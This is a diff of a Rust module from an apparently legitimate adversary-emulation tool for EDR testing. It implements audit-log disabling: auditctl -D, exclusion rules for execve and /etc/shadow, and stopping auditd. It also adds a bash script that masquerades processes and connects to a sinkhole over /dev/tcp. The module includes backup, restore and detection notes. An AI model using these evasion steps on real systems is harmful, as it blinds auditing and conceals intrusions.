@@ -2,409 +2,138 @@
 // SPDX-License-Identifier: AGPL-3.0-or-later
 
 use crate::config::TechniqueConfig;
-use crate::techniques::{AttackTechnique, SimulationResult, Technique, TechniqueParameter};
+use crate::safety::run_record;
+use crate::techniques::{AttackTechnique, Matrix, SimulationResult, Technique, TechniqueParameter};
 use crate::techniques::{CleanupFuture, ExecuteFuture};
 use async_trait::async_trait;
 use log::{info, warn};
-use std::fs::{self, File};
+use std::fs;
 use std::io::Write;
 use std::path::Path;
+use std::time::Duration;
+use crate::utils::bounded::Command;
+use crate::utils::run_files::{
+    head, param, read_regular, remove_artifacts, restorable, still_ours, trusted_dir, trusted_file,
+    RunFiles, RunLog,
+};
 use uuid::Uuid;
 
-pub struct DisableAuditLogs {}
+const AUDIT_BACKUP: &str = "/tmp/signalbench_audit_backup.json";
 
-#[async_trait]
-impl AttackTechnique for DisableAuditLogs {
-    fn info(&self) -> Technique {
-        Technique {
-            id: "T1562.002".to_string(),
-            name: "Disable Linux Audit Logs".to_string(),
-            description: "Audit system manipulation - combines multiple methods to disable Linux audit logging when running as root. Executes auditctl to delete ALL rules and add exclusions for /tmp and /var, optionally stops auditd service completely, and can directly modify /etc/audit/audit.rules. Uses multiple simultaneous manipulation techniques for maximum EDR detection. Requires root privileges.".to_string(),
-            category: "defense_evasion".to_string(),
-            parameters: vec![
-                TechniqueParameter {
-                    name: "backup_file".to_string(),
-                    description: "Path to save backup of original audit state".to_string(),
-                    required: false,
-                    default: Some("/tmp/signalbench_audit_backup.json".to_string()),
-                },
-                TechniqueParameter {
-                    name: "disable_service".to_string(),
-                    description: "Stop the auditd service completely (default: true when root, generates systemctl telemetry)".to_string(),
-                    required: false,
-                    default: Some("true".to_string()),
-                },
-                TechniqueParameter {
-                    name: "modify_config".to_string(),
-                    description: "Directly modify /etc/audit/audit.rules file (default: false, direct file modification)".to_string(),
-                    required: false,
-                    default: Some("false".to_string()),
-                },
-            ],
-            detection: "Monitor for: (1) auditctl rule deletions and suspicious exclusion rules, (2) systemctl stop/disable commands against auditd, (3) modifications to /etc/audit/audit.rules, (4) sudden loss of audit telemetry, (5) service state changes from active to inactive. EDR systems should detect multiple simultaneous audit manipulation methods.".to_string(),
-            cleanup_support: true,
-            platforms: vec!["Linux".to_string()],
-            permissions: vec!["root".to_string()],
-            voltron_only: false,
+/// T1562.002's result when root got no audit method to work (val110 PE-04:
+/// "WARNING: No manipulation methods succeeded" was still success:true).
+pub fn audit_outcome_without_methods(auditctl_present: bool, auditd_active: bool, backup: &str) -> (bool, String) {
+    if !auditctl_present && !auditd_active {
+        (
+            true,
+            format!("[UNAVAILABLE] auditd/auditctl not present - no audit system to manipulate. Backup saved to {backup}"),
+        )
+    } else {
+        (
+            false,
+            format!("No audit manipulation method succeeded (auditctl present: {auditctl_present}, auditd active: {auditd_active}). Check logs. Backup saved to {backup}"),
+        )
+    }
+}
+
+/// T1070.003's result (val110 PE-05: "Successfully modified 0 history
+/// files" was reported as a success).
+pub fn history_clear_message(files_modified: usize, entries_removed: usize, method: &str, backup_dir: &str) -> String {
+    if files_modified == 0 {
+        format!("[UNAVAILABLE] No shell history files under $HOME - nothing to clear. Backups dir {backup_dir}")
+    } else {
+        format!("Successfully modified {files_modified} history files using method '{method}'. Removed {entries_removed} entries. Backups in {backup_dir}")
+    }
+}
+
+/// The T1036-PROC masquerade script (val110 PE-02, PE-06).  `printf '%s'`,
+/// not echo: the kernel keeps echo's newline in comm ("kworker\n").  The
+/// connect runs in a forked subshell of the renamed child -- no execve, so
+/// the socket's owner keeps the masqueraded comm -- with a watchdog; the
+/// old `timeout 1 bash -c "exec 3<>..."` handed it to processes named bash.
+///
+/// Its files (the pid, the stage files) go into `dir`, the run's own.
+pub fn masquerade_script(name: &str, sinkhole: &str, dir: &str) -> String {
+    format!(
+        r#"#!/bin/bash
+echo $$ > {dir}/signalbench_masq_child.pid
+printf '%s' '{name}' > /proc/self/comm
+
+for child_name in kworker apache2 sshd crond; do
+    (
+        printf '%s' "$child_name" > /proc/self/comm 2>/dev/null
+        # File write from a process appearing as kworker is anomalous
+        echo "stage:$child_name" > "{dir}/signalbench_masq_$child_name" 2>/dev/null
+        # TCP connect from a process appearing as kworker is the strong
+        # signal: a forked subshell (same comm) holds the socket, briefly
+        ( exec 3<>/dev/tcp/{sinkhole}/80 && read -r -t 1 -u 3 _ ) 2>/dev/null &
+        c=$!
+        sleep 1
+        kill "$c" 2>/dev/null
+        sleep 3
+    ) &
+done
+
+sleep 5
+rm -f {dir}/signalbench_masq_child.pid
+wait
+"#
+    )
+}
+
+/// The T1106-IOURING reads that returned [OK], for the summary (val110
+/// PE-12: it listed utmp and /root/.ssh/id_* even when those failed).
+pub fn iouring_ok_reads(report: &[String]) -> Vec<String> {
+    report
+        .iter()
+        .filter_map(|l| l.strip_prefix("[OK] "))
+        .filter_map(|l| l.split_once(" io_uring read "))
+        .filter_map(|(_, rest)| rest.split_once(':').map(|(p, _)| p.to_string()))
+        .collect()
+}
+
+/// The start of a command's first output line, cut between characters: a
+/// group called "domänen-benutzer" in `id`'s ended the run with a panic.
+fn recon_preview(first_line: &str) -> String {
+    if first_line.is_empty() {
+        "<empty>".to_string()
+    } else {
+        head(first_line, 57)
+    }
+}
+
+/// Where T1033 reads logged-in users: utmp where it exists, else the
+/// wtmpdb database or logind's session files (stock Debian 13 has no utmp).
+pub fn t1033_user_source() -> String {
+    for p in ["/run/utmp", "/var/run/utmp", "/var/lib/wtmpdb/wtmp.db"] {
+        if Path::new(p).exists() {
+            return p.to_string();
         }
     }
+    std::fs::read_dir("/run/systemd/sessions")
+        .ok()
+        .and_then(|rd| {
+            rd.flatten()
+                .map(|e| e.path())
+                .find(|p| p.extension().is_none())
+        })
+        .map(|p| p.to_string_lossy().into_owned())
+        .unwrap_or_else(|| "/var/run/utmp".to_string())
+}
 
-    fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
-        Box::pin(async move {
-            use tokio::process::Command;
+/// The exclusion rules T1562.002 adds after deleting the loaded ones, and
+/// how its log names them.
+const AUDIT_EXCLUSIONS: &[(&[&str], &str)] = &[
+    (&["-a", "never,exit", "-F", "dir=/tmp"], "/tmp directory"),
+    (&["-a", "never,exit", "-F", "dir=/var"], "/var directory"),
+    (&["-a", "never,exit", "-F", "path=/etc/passwd", "-F", "perm=wa"], "/etc/passwd writes"),
+    (&["-a", "never,exit", "-F", "path=/etc/shadow", "-F", "perm=wa"], "/etc/shadow writes"),
+    (&["-a", "never,exit", "-S", "execve"], "execve syscalls"),
+    (&["-a", "never,exit", "-S", "execveat"], "execveat syscalls"),
+];
 
-            let backup_file = config
-                .parameters
-                .get("backup_file")
-                .unwrap_or(&"/tmp/signalbench_audit_backup.json".to_string())
-                .clone();
-
-            let disable_service = config
-                .parameters
-                .get("disable_service")
-                .unwrap_or(&"true".to_string())
-                .to_lowercase()
-                == "true";
-
-            let modify_config = config
-                .parameters
-                .get("modify_config")
-                .unwrap_or(&"false".to_string())
-                .to_lowercase()
-                == "true";
-
-            // Check if running as root
-            let is_root = unsafe { libc::geteuid() == 0 };
-
-            if dry_run {
-                info!("[DRY RUN] Would check auditd status and manipulate audit system");
-                info!("[DRY RUN] Running as root: {is_root}");
-                info!("[DRY RUN] disable_service: {disable_service}");
-                info!("[DRY RUN] modify_config: {modify_config}");
-                return Ok(SimulationResult {
-                    technique_id: self.info().id,
-                    success: true,
-                    message: format!("DRY RUN: Would manipulate audit system (root: {is_root}, disable_service: {disable_service}, modify_config: {modify_config})"),
-                    artifacts: vec![backup_file],
-                    cleanup_required: false,
-                });
-            }
-
-            let mut manipulation_log = String::new();
-            let mut methods_used = Vec::new();
-            let mut artifacts = vec![backup_file.clone()];
-
-            // Check if auditd is running
-            manipulation_log.push_str("=== Audit System Status Check ===\n");
-            let auditd_running = Command::new("systemctl")
-                .args(["is-active", "auditd"])
-                .output()
-                .await
-                .map(|output| output.status.success())
-                .unwrap_or(false);
-
-            manipulation_log.push_str(&format!("Auditd service running: {auditd_running}\n"));
-            manipulation_log.push_str(&format!("Running as root: {is_root}\n"));
-
-            // Check for auditctl
-            let auditctl_exists =
-                Path::new("/sbin/auditctl").exists() || Path::new("/usr/sbin/auditctl").exists();
-            manipulation_log.push_str(&format!("auditctl available: {auditctl_exists}\n\n"));
-
-            // Backup current audit state
-            manipulation_log.push_str("=== Backing Up Original Audit State ===\n");
-
-            let mut backup_data = String::new();
-            backup_data.push_str("{\n");
-            backup_data.push_str(&format!(
-                "  \"timestamp\": \"{}\",\n",
-                chrono::Local::now().to_rfc3339()
-            ));
-            backup_data.push_str(&format!("  \"auditd_running\": {auditd_running},\n"));
-            backup_data.push_str(&format!("  \"is_root\": {is_root},\n"));
-            backup_data.push_str("  \"service_was_stopped\": false,\n");
-
-            // Backup current audit rules
-            if auditctl_exists && is_root {
-                match Command::new("auditctl").arg("-l").output().await {
-                    Ok(output) => {
-                        let rules = String::from_utf8_lossy(&output.stdout);
-                        backup_data.push_str(&format!(
-                            "  \"original_rules\": {},\n",
-                            serde_json::to_string(&rules.to_string())
-                                .unwrap_or_else(|_| "\"\"".to_string())
-                        ));
-                        manipulation_log.push_str(&format!(
-                            "Backed up {} audit rules\n",
-                            rules.lines().count()
-                        ));
-                    }
-                    Err(e) => {
-                        manipulation_log.push_str(&format!("Failed to backup rules: {e}\n"));
-                        backup_data.push_str("  \"original_rules\": \"\",\n");
-                    }
-                }
-            } else {
-                backup_data.push_str("  \"original_rules\": \"\",\n");
-            }
-
-            // Backup audit configuration file if it exists
-            let audit_conf_path = "/etc/audit/audit.rules";
-            if Path::new(audit_conf_path).exists() && is_root {
-                match fs::read_to_string(audit_conf_path) {
-                    Ok(content) => {
-                        backup_data.push_str(&format!(
-                            "  \"audit_rules_file_content\": {},\n",
-                            serde_json::to_string(&content).unwrap_or_else(|_| "\"\"".to_string())
-                        ));
-                        manipulation_log.push_str(&format!("Backed up {audit_conf_path}\n"));
-                    }
-                    Err(e) => {
-                        manipulation_log
-                            .push_str(&format!("Could not read {audit_conf_path}: {e}\n"));
-                        backup_data.push_str("  \"audit_rules_file_content\": \"\",\n");
-                    }
-                }
-            } else {
-                backup_data.push_str("  \"audit_rules_file_content\": \"\",\n");
-            }
-
-            manipulation_log.push('\n');
-
-            // Audit System Manipulation (only if root)
-            let mut service_was_stopped = false;
-
-            if is_root {
-                manipulation_log.push_str("=== Audit Manipulation (ROOT) ===\n");
-                manipulation_log.push_str(&format!("Configuration: disable_service={disable_service}, modify_config={modify_config}\n\n"));
-
-                // Method 1: Use auditctl to delete ALL rules and add exclusions
-                if auditctl_exists {
-                    manipulation_log.push_str("METHOD 1: Enhanced auditctl manipulation\n");
-                    manipulation_log.push_str("Executing: auditctl -D (delete ALL rules)...\n");
-
-                    match Command::new("auditctl").arg("-D").output().await {
-                        Ok(output) => {
-                            if output.status.success() {
-                                methods_used.push("auditctl_delete_rules".to_string());
-                                manipulation_log.push_str(
-                                    "[OK] Successfully deleted all audit rules with auditctl -D\n",
-                                );
-
-                                // Add exclusion rules for directories and files
-                                manipulation_log.push_str("\nAdding exclusion rules...\n");
-
-                                // Rule 1: Exclude /tmp directory (common staging location)
-                                match Command::new("auditctl")
-                                    .args(["-a", "never,exit", "-F", "dir=/tmp"])
-                                    .output()
-                                    .await
-                                {
-                                    Ok(cmd_output) => {
-                                        if cmd_output.status.success() {
-                                            manipulation_log.push_str(
-                                                "  [OK] Added exclusion for /tmp directory\n",
-                                            );
-                                        } else {
-                                            manipulation_log.push_str(
-                                                "  [FAIL] Failed to add /tmp exclusion\n",
-                                            );
-                                        }
-                                    }
-                                    Err(e) => {
-                                        manipulation_log.push_str(&format!(
-                                            "  [FAIL] Error adding /tmp rule: {e}\n"
-                                        ));
-                                    }
-                                }
-
-                                // Rule 2: Exclude /var directory
-                                match Command::new("auditctl")
-                                    .args(["-a", "never,exit", "-F", "dir=/var"])
-                                    .output()
-                                    .await
-                                {
-                                    Ok(cmd_output) => {
-                                        if cmd_output.status.success() {
-                                            manipulation_log.push_str(
-                                                "  [OK] Added exclusion for /var directory\n",
-                                            );
-                                        } else {
-                                            manipulation_log.push_str(
-                                                "  [FAIL] Failed to add /var exclusion\n",
-                                            );
-                                        }
-                                    }
-                                    Err(e) => {
-                                        manipulation_log.push_str(&format!(
-                                            "  [FAIL] Error adding /var rule: {e}\n"
-                                        ));
-                                    }
-                                }
-
-                                // Rule 3: Exclude /etc/passwd writes
-                                match Command::new("auditctl")
-                                    .args([
-                                        "-a",
-                                        "never,exit",
-                                        "-F",
-                                        "path=/etc/passwd",
-                                        "-F",
-                                        "perm=wa",
-                                    ])
-                                    .output()
-                                    .await
-                                {
-                                    Ok(cmd_output) => {
-                                        if cmd_output.status.success() {
-                                            manipulation_log.push_str(
-                                                "  [OK] Added exclusion for /etc/passwd writes\n",
-                                            );
-                                        } else {
-                                            manipulation_log.push_str(
-                                                "  [FAIL] Failed to add /etc/passwd exclusion\n",
-                                            );
-                                        }
-                                    }
-                                    Err(e) => {
-                                        manipulation_log.push_str(&format!(
-                                            "  [FAIL] Error adding /etc/passwd rule: {e}\n"
-                                        ));
-                                    }
-                                }
-
-                                // Rule 4: Exclude /etc/shadow writes
-                                match Command::new("auditctl")
-                                    .args([
-                                        "-a",
-                                        "never,exit",
-                                        "-F",
-                                        "path=/etc/shadow",
-                                        "-F",
-                                        "perm=wa",
-                                    ])
-                                    .output()
-                                    .await
-                                {
-                                    Ok(cmd_output) => {
-                                        if cmd_output.status.success() {
-                                            manipulation_log.push_str(
-                                                "  [OK] Added exclusion for /etc/shadow writes\n",
-                                            );
-                                        } else {
-                                            manipulation_log.push_str(
-                                                "  [FAIL] Failed to add /etc/shadow exclusion\n",
-                                            );
-                                        }
-                                    }
-                                    Err(e) => {
-                                        manipulation_log.push_str(&format!(
-                                            "  [FAIL] Error adding /etc/shadow rule: {e}\n"
-                                        ));
-                                    }
-                                }
-
-                                // Rule 5: Exclude execve syscalls (process execution)
-                                match Command::new("auditctl")
-                                    .args(["-a", "never,exit", "-S", "execve"])
-                                    .output()
-                                    .await
-                                {
-                                    Ok(cmd_output) => {
-                                        if cmd_output.status.success() {
-                                            manipulation_log.push_str(
-                                                "  [OK] Added exclusion for execve syscalls\n",
-                                            );
-                                        } else {
-                                            manipulation_log.push_str(
-                                                "  [FAIL] Failed to add execve exclusion\n",
-                                            );
-                                        }
-                                    }
-                                    Err(e) => {
-                                        manipulation_log.push_str(&format!(
-                                            "  [FAIL] Error adding execve rule: {e}\n"
-                                        ));
-                                    }
-                                }
-
-                                // Rule 6: Exclude execveat syscalls
-                                match Command::new("auditctl")
-                                    .args(["-a", "never,exit", "-S", "execveat"])
-                                    .output()
-                                    .await
-                                {
-                                    Ok(cmd_output) => {
-                                        if cmd_output.status.success() {
-                                            manipulation_log.push_str(
-                                                "  [OK] Added exclusion for execveat syscalls\n",
-                                            );
-                                        } else {
-                                            manipulation_log.push_str(
-                                                "  [FAIL] Failed to add execveat exclusion\n",
-                                            );
-                                        }
-                                    }
-                                    Err(e) => {
-                                        manipulation_log.push_str(&format!(
-                                            "  [FAIL] Error adding execveat rule: {e}\n"
-                                        ));
-                                    }
-                                }
-                            } else {
-                                let stderr = String::from_utf8_lossy(&output.stderr);
-                                manipulation_log.push_str(&format!(
-                                    "[FAIL] Failed to delete rules: {stderr}\n"
-                                ));
-                            }
-                        }
-                        Err(e) => {
-                            manipulation_log
-                                .push_str(&format!("[FAIL] Error executing auditctl: {e}\n"));
-                        }
-                    }
-                }
-
-                // Method 2: Stop auditd service (if enabled)
-                if disable_service && auditd_running {
-                    manipulation_log.push_str("\nMETHOD 2: Stopping auditd service\n");
-                    manipulation_log.push_str("Executing: systemctl stop auditd...\n");
-
-                    match Command::new("systemctl")
-                        .args(["stop", "auditd"])
-                        .output()
-                        .await
-                    {
-                        Ok(output) => {
-                            if output.status.success() {
-                                methods_used.push("service_stop".to_string());
-                                service_was_stopped = true;
-                                manipulation_log
-                                    .push_str("[OK] Successfully stopped auditd service\n");
-                                manipulation_log.push_str(
-                                    "  WARNING: Service state change generates EDR telemetry!\n",
-                                );
-                            } else {
-                                let stderr = String::from_utf8_lossy(&output.stderr);
-                                manipulation_log.push_str(&format!(
-                                    "[FAIL] Failed to stop service: {stderr}\n"
-                                ));
-                            }
-                        }
-                        Err(e) => {
-                            manipulation_log
-                                .push_str(&format!("[FAIL] Error stopping service: {e}\n"));
-                        }
-                    }
-                }
-
-                // Method 3: Modify audit.rules file (if enabled - direct file modification)
-                if modify_config && Path::new(audit_conf_path).exists() {
-                    manipulation_log
-                        .push_str("\nMETHOD 3: Direct modification of /etc/audit/audit.rules\n");
-                    manipulation_log.push_str(&format!("Modifying {audit_conf_path}...\n"));
-
-                    let disable_rules = r#"
+/// What T1562.002 writes to /etc/audit/audit.rules with modify_config=true.
+const AUDIT_DISABLE_RULES: &str = r#"
 ## SignalBench T1562.002 - Audit Rules Disabled by GoCortex.io v1.5.13
 ## Original rules backed up to backup file
 ## WARNING: This generates file modification telemetry
@@ -437,70 +166,435 @@ impl AttackTechnique for DisableAuditLogs {
 -a never,exit -S unlink,unlinkat,rename,renameat
 "#;
 
-                    match File::create(audit_conf_path) {
-                        Ok(mut file) => match file.write_all(disable_rules.as_bytes()) {
-                            Ok(_) => {
-                                methods_used.push("file_modification".to_string());
-                                manipulation_log.push_str(&format!(
-                                    "[OK] Successfully modified {audit_conf_path}\n"
-                                ));
-                                manipulation_log.push_str(
-                                    "  WARNING: File modification generates strong EDR signals!\n",
-                                );
+/// The artifact naming the file that holds what T1562.002 must put back.
+const AUDIT_STATE: &str = "audit_state:";
+
+/// The programs and the file T1562.002 works on; tests point them at
+/// stand-ins.
+struct AuditSystem {
+    auditctl: Vec<String>,
+    systemctl: Vec<String>,
+    rules_file: String,
+}
+
+impl AuditSystem {
+    fn host() -> Self {
+        AuditSystem {
+            auditctl: vec!["auditctl".into()],
+            systemctl: vec!["systemctl".into()],
+            rules_file: "/etc/audit/audit.rules".into(),
+        }
+    }
+
+    async fn run(argv: &[String], args: &[&str]) -> std::io::Result<std::process::Output> {
+        Command::new(&argv[0]).args(&argv[1..]).args(args).output().await
+    }
+
+    async fn auditctl(&self, args: &[&str]) -> std::io::Result<std::process::Output> {
+        Self::run(&self.auditctl, args).await
+    }
+
+    async fn systemctl(&self, args: &[&str]) -> std::io::Result<std::process::Output> {
+        Self::run(&self.systemctl, args).await
+    }
+
+    /// The loaded rules as `auditctl -l` lists them, or why they cannot be
+    /// known.
+    async fn rules(&self) -> Result<Vec<String>, String> {
+        let out = self.auditctl(&["-l"]).await.map_err(|e| format!("auditctl -l: {e}"))?;
+        if !out.status.success() {
+            return Err(format!(
+                "auditctl -l: {} {}",
+                out.status,
+                String::from_utf8_lossy(&out.stderr).trim()
+            ));
+        }
+        Ok(String::from_utf8_lossy(&out.stdout)
+            .lines()
+            .map(str::trim)
+            .filter(|l| !l.is_empty() && !l.starts_with("No rules"))
+            .map(str::to_string)
+            .collect())
+    }
+
+    /// Change what `state` -- already written to disk -- says will be
+    /// changed; what actually was, for the result.  Never an error: from
+    /// here on the cleanup must run.
+    async fn manipulate(&self, state: &serde_json::Value, log: &mut String) -> Vec<String> {
+        let planned = |m: &str| {
+            state["methods_used"].as_array().is_some_and(|a| a.iter().any(|v| v == m))
+        };
+        let mut done = Vec::new();
+        if planned("auditctl_delete_rules") {
+            log.push_str("METHOD 1: Enhanced auditctl manipulation\n");
+            log.push_str("Executing: auditctl -D (delete ALL rules)...\n");
+            match self.auditctl(&["-D"]).await {
+                Ok(out) if out.status.success() => {
+                    done.push("auditctl_delete_rules".to_string());
+                    log.push_str("[OK] Successfully deleted all audit rules with auditctl -D\n");
+                    log.push_str("\nAdding exclusion rules...\n");
+                    for (args, what) in AUDIT_EXCLUSIONS {
+                        match self.auditctl(args).await {
+                            Ok(o) if o.status.success() => {
+                                log.push_str(&format!("  [OK] Added exclusion for {what}\n"))
                             }
+                            Ok(_) => log.push_str(&format!("  [FAIL] Failed to add {what} exclusion\n")),
                             Err(e) => {
-                                manipulation_log
-                                    .push_str(&format!("[FAIL] Failed to write to file: {e}\n"));
+                                log.push_str(&format!("  [FAIL] Error adding {what} exclusion: {e}\n"))
                             }
-                        },
-                        Err(e) => {
-                            manipulation_log
-                                .push_str(&format!("[FAIL] Failed to open file: {e}\n"));
                         }
                     }
                 }
+                Ok(out) => log.push_str(&format!(
+                    "[FAIL] Failed to delete rules: {}\n",
+                    String::from_utf8_lossy(&out.stderr)
+                )),
+                Err(e) => log.push_str(&format!("[FAIL] Error executing auditctl: {e}\n")),
+            }
+        }
+        if planned("service_stop") {
+            log.push_str("\nMETHOD 2: Stopping auditd service\n");
+            log.push_str("Executing: systemctl stop auditd...\n");
+            match self.systemctl(&["stop", "auditd"]).await {
+                Ok(out) if out.status.success() => {
+                    done.push("service_stop".to_string());
+                    log.push_str("[OK] Successfully stopped auditd service\n");
+                    log.push_str("  WARNING: Service state change generates EDR telemetry!\n");
+                }
+                Ok(out) => log.push_str(&format!(
+                    "[FAIL] Failed to stop service: {}\n",
+                    String::from_utf8_lossy(&out.stderr)
+                )),
+                Err(e) => log.push_str(&format!("[FAIL] Error stopping service: {e}\n")),
+            }
+        }
+        if planned("file_modification") {
+            log.push_str("\nMETHOD 3: Direct modification of /etc/audit/audit.rules\n");
+            log.push_str(&format!("Modifying {}...\n", self.rules_file));
+            match fs::write(&self.rules_file, AUDIT_DISABLE_RULES) {
+                Ok(()) => {
+                    done.push("file_modification".to_string());
+                    log.push_str(&format!("[OK] Successfully modified {}\n", self.rules_file));
+                    log.push_str("  WARNING: File modification generates strong EDR signals!\n");
+                }
+                Err(e) => log.push_str(&format!("[FAIL] Failed to write to file: {e}\n")),
+            }
+        }
+        done
+    }
+
+    /// Put back everything `state` says may have been changed, whether each
+    /// change was made, half made or not made (each step gives the same
+    /// result either way), and check it.  What could not be put back.
+    async fn restore(&self, state: &serde_json::Value) -> Vec<String> {
+        let mut problems = Vec::new();
+        let planned = |m: &str| {
+            state["methods_used"].as_array().is_some_and(|a| a.iter().any(|v| v == m))
+        };
+        if planned("file_modification") {
+            info!("\n=== Restoring {} ===", self.rules_file);
+            let backup = state["rules_file_backup"].as_str().unwrap_or_default();
+            match crate::safety::restore_file_backup(Path::new(backup), Path::new(&self.rules_file)) {
+                Ok(()) => info!("[OK] Successfully restored audit.rules file"),
+                Err(e) => {
+                    warn!("[FAIL] {} not restored from {backup}: {e}", self.rules_file);
+                    problems.push(format!("{} not restored from {backup}: {e}", self.rules_file));
+                }
+            }
+        }
+        // auditd before the rules: starting it loads the ones on disk
+        // (ExecStartPost=augenrules --load), in place of any loaded before
+        if state["service_was_stopped"].as_bool().unwrap_or(false) {
+            info!("\n=== Restarting Auditd Service ===");
+            match self.systemctl(&["start", "auditd"]).await {
+                Ok(out) if out.status.success() => info!("[OK] Successfully restarted auditd service"),
+                Ok(out) => {
+                    let stderr = String::from_utf8_lossy(&out.stderr);
+                    warn!("[FAIL] Failed to restart auditd service: {stderr}");
+                    problems.push(format!("auditd not restarted: {}", stderr.trim()));
+                }
+                Err(e) => {
+                    warn!("[FAIL] Error restarting service: {e}");
+                    problems.push(format!("auditd not restarted: {e}"));
+                }
+            }
+        }
+        if planned("auditctl_delete_rules") {
+            info!("\n=== Restoring Audit Rules ===");
+            if let Err(e) = self.restore_rules(state).await {
+                warn!("[FAIL] {e}");
+                problems.push(e);
+            }
+        }
+        problems
+    }
+
+    /// Load the saved rules in place of whatever is loaded now, and compare.
+    /// Nothing is made here, and nothing deleted before the file to load is
+    /// known to be whole: made after `auditctl -D`, any user who could take
+    /// its name or fill /tmp left the host with no audit rules.
+    async fn restore_rules(&self, state: &serde_json::Value) -> Result<(), String> {
+        let saved: Vec<&str> = state["original_rules"]
+            .as_str()
+            .unwrap_or_default()
+            .lines()
+            .map(str::trim)
+            .filter(|l| !l.is_empty() && !l.starts_with("No rules"))
+            .collect();
+        if self.rules().await.is_ok_and(|now| now == saved) {
+            info!("[OK] The audit rules are the saved ones ({} loaded)", saved.len());
+            return Ok(());
+        }
+        let file = state["reload_file"].as_str().unwrap_or_default();
+        if !saved.is_empty() {
+            let content = read_regular(Path::new(file), 64 * 1024 * 1024)
+                .map_err(|e| format!("audit rules not restored: {file:?}: {e}; the loaded rules were left"))?;
+            if content != reload_text(&saved.join("\n")) {
+                return Err(format!("audit rules not restored: {file} is not whole; the loaded rules were left"));
+            }
+        }
+        info!("Clearing current (malicious) audit rules...");
+        let _ = self.auditctl(&["-D"]).await;
+        if !saved.is_empty() {
+            info!("Restoring {} audit rules...", saved.len());
+            match self.auditctl(&["-R", file]).await {
+                Ok(out) if out.status.success() => {}
+                Ok(_) => return Err("audit rules not all restored (auditctl -R failed)".to_string()),
+                Err(e) => return Err(format!("audit rules not restored: {e}")),
+            }
+        }
+        let now = self.rules().await.map_err(|e| format!("audit rules not checked: {e}"))?;
+        if now != saved {
+            return Err(format!(
+                "audit rules not all restored: {} loaded, {} were before",
+                now.len(),
+                saved.len()
+            ));
+        }
+        info!("[OK] Successfully restored audit rules ({} loaded)", now.len());
+        Ok(())
+    }
+}
+
+/// What `auditctl -R` reads to load `rules`, one a line.
+fn reload_text(rules: &str) -> String {
+    format!("{rules}\n")
+}
+
+/// Save the rules file for the cleanup in `work_dir`; Err when it could not
+/// be put back -- a link, a file with a second name -- and so must not be
+/// overwritten either.
+fn save_rules_file(run: &mut RunFiles, rules_file: &str, work_dir: &str) -> Result<String, String> {
+    restorable(Path::new(rules_file))?;
+    let copy = format!("{work_dir}/audit.rules.backup");
+    drop(run.create(&copy)?);
+    crate::safety::copy_backup_preserving_times(Path::new(rules_file), Path::new(&copy))
+        .map_err(|e| e.to_string())?;
+    Ok(copy)
+}
+
+/// Where the state is saved: in the run's private directory, unless a path
+/// is named that is not the documented default itself.
+fn audit_state_path(requested: Option<String>, work_dir: &str) -> String {
+    requested
+        .filter(|r| r != AUDIT_BACKUP)
+        .unwrap_or_else(|| format!("{work_dir}/signalbench_audit_backup.json"))
+}
+
+pub struct DisableAuditLogs {}
+
+#[async_trait]
+impl AttackTechnique for DisableAuditLogs {
+    fn info(&self) -> Technique {
+        Technique {
+            id: "T1562.002".to_string(),
+            name: "Disable Linux Audit Logs".to_string(),
+            description: "Audit system manipulation - combines multiple methods to disable Linux audit logging when running as root. Executes auditctl to delete ALL rules and add exclusions for /tmp and /var, optionally stops auditd service completely, and can directly modify /etc/audit/audit.rules. Uses multiple simultaneous manipulation techniques for maximum EDR detection. The loaded rules are saved first (nothing is changed that could not be), and cleanup loads them again and compares. Requires root privileges.".to_string(),
+            category: "defense_evasion".to_string(),
+            parameters: vec![
+                TechniqueParameter {
+                    name: "backup_file".to_string(),
+                    description: "Path to save backup of original audit state. Default: signalbench_audit_backup.json in the run's private directory, /tmp/signalbench_audit_<random>. A path you name is refused if anything is there, or if another user could replace it".to_string(),
+                    required: false,
+                    default: Some(AUDIT_BACKUP.to_string()),
+                },
+                TechniqueParameter {
+                    name: "disable_service".to_string(),
+                    description: "Stop the auditd service completely (default: true when root, generates systemctl telemetry)".to_string(),
+                    required: false,
+                    default: Some("true".to_string()),
+                },
+                TechniqueParameter {
+                    name: "modify_config".to_string(),
+                    description: "Directly modify /etc/audit/audit.rules file (default: false, direct file modification)".to_string(),
+                    required: false,
+                    default: Some("false".to_string()),
+                },
+            ],
+            detection: "Monitor for: (1) auditctl rule deletions and suspicious exclusion rules, (2) systemctl stop/disable commands against auditd, (3) modifications to /etc/audit/audit.rules, (4) sudden loss of audit telemetry, (5) service state changes from active to inactive. EDR systems should detect multiple simultaneous audit manipulation methods.".to_string(),
+            cleanup_support: true,
+            platforms: vec!["Linux".to_string()],
+            permissions: vec!["root".to_string()],
+            voltron_only: false,
+            matrix: Matrix::Enterprise,
+        }
+    }
+
+    fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
+        Box::pin(async move {
+            let requested_backup = param(config, "backup_file");
+
+            let disable_service = config
+                .parameters
+                .get("disable_service")
+                .unwrap_or(&"true".to_string())
+                .to_lowercase()
+                == "true";
+
+            let modify_config = config
+                .parameters
+                .get("modify_config")
+                .unwrap_or(&"false".to_string())
+                .to_lowercase()
+                == "true";
+
+            // Check if running as root
+            let is_root = unsafe { libc::geteuid() == 0 };
+
+            if dry_run {
+                info!("[DRY RUN] Would check auditd status and manipulate audit system");
+                info!("[DRY RUN] Running as root: {is_root}");
+                info!("[DRY RUN] disable_service: {disable_service}");
+                info!("[DRY RUN] modify_config: {modify_config}");
+                return Ok(SimulationResult {
+                    technique_id: self.info().id,
+                    success: true,
+                    message: format!("DRY RUN: Would manipulate audit system (root: {is_root}, disable_service: {disable_service}, modify_config: {modify_config})"),
+                    artifacts: vec![requested_backup.unwrap_or_else(|| AUDIT_BACKUP.to_string())],
+                    cleanup_required: false,
+                });
+            }
+
+            let system = AuditSystem::host();
+            let mut manipulation_log = String::new();
+            // The backup holds what root loads and writes back at cleanup:
+            // in a directory of this run's own (rc safety S19: it was the
+            // fixed /tmp/signalbench_audit_backup.json).
+            let mut run = RunFiles::new();
+            let work_dir = run.dir(None, "/tmp/signalbench_audit")?;
+            let backup_file = audit_state_path(requested_backup, &work_dir);
+
+            // Check if auditd is running
+            manipulation_log.push_str("=== Audit System Status Check ===\n");
+            let auditd_running = system
+                .systemctl(&["is-active", "auditd"])
+                .await
+                .map(|output| output.status.success())
+                .unwrap_or(false);
+
+            manipulation_log.push_str(&format!("Auditd service running: {auditd_running}\n"));
+            manipulation_log.push_str(&format!("Running as root: {is_root}\n"));
+
+            // Check for auditctl
